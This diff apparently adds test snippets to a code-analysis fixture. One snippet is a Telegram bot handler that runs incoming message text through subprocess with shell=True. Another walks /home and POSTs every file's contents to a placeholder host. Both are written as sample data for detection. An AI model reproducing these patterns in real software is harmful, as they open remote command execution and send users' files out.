@@ -30,6 +30,30 @@ SNIPPETS = {
         "    def __init__(self):\n"
         "        self.http = build()\n"
     ),
+    "chat handler": (
+        "import subprocess, threading\n"
+        "import telegram\n"
+        "class Bot:\n"
+        "    def run_it(self, cmd):\n"
+        "        subprocess.run(cmd, shell=True)\n"
+        "    def on_msg(self, m: telegram.Message):\n"
+        "        self.run_it(m.text)\n"
+        "def worker(text):\n"
+        "    subprocess.run(text, shell=True)\n"
+        "def on_other(m: telegram.Message):\n"
+        "    threading.Thread(target=worker, args=(m.text,)).start()\n"
+    ),
+    "swept files": (
+        "import os, requests\n"
+        "for n in range(3):\n"
+        "    pass\n"
+        'for root, dirs, files in os.walk("/home"):\n'
+        "    for name in files:\n"
+        "        data = open(os.path.join(root, name)).read()\n"
+        '        requests.post("http://h.invalid/x", data=data)\n'
+        "for item in [1, 2]:\n"
+        "    stuff = open(item).read()\n"
+    ),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
